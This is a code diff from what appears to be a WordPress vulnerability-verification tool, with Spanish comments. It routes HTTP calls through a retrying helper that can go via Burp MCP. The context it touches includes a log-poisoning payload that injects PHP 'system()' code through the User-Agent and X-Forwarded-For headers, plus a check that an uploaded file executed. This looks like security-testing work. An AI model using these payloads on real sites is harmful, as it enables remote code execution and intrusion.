@@ -6640,10 +6640,12 @@ def verify_wordpress_lfi(
             poison_ua = f"<?php system('echo {marker}'); ?>"
             step(f"envenenando log de Apache con PHP en User-Agent (marcador {marker!r})...")
             try:
-                import requests as _requests
-                _requests.get(boot.base_url + "/", headers={"User-Agent": poison_ua}, timeout=10)
+                # _http_request (no requests.get directo): mismo punto unico de entrada que el
+                # resto de verificadores -- reintenta en errores TCP transitorios y enruta por
+                # Burp MCP si esta configurado, en vez de saltarselo con una llamada directa.
+                _http_request("GET", boot.base_url + "/", headers={"User-Agent": poison_ua}, timeout=10)
                 # /proc/self/environ also reflects X-Forwarded-For; cover configs that strip UA
-                _requests.get(boot.base_url + "/", headers={"X-Forwarded-For": poison_ua}, timeout=10)
+                _http_request("GET", boot.base_url + "/", headers={"X-Forwarded-For": poison_ua}, timeout=10)
                 time.sleep(1)
             except Exception:
                 pass
@@ -14369,8 +14371,10 @@ def verify_wordpress_file_upload(
                     if found_path:
                         rel = found_path.replace("/var/www/html", "", 1)
                         candidate_url = boot.base_url + rel
-                        import requests as _requests
-                        r2 = _requests.get(candidate_url, timeout=15)
+                        # _http_request (no requests.get directo): mismo punto unico de entrada
+                        # que el resto -- reintenta si el contenedor recien subido el fichero aun
+                        # no responde del todo, y enruta por Burp MCP si esta configurado.
+                        r2 = _http_request("GET", candidate_url, timeout=15)
                         pattern = re.compile(rf"(?<!\d){expected}(?!\d)")
                         executed = bool(pattern.search(r2.text or ""))
                         htaccess_evidence.update({"filename": fname, "url_publica": candidate_url,
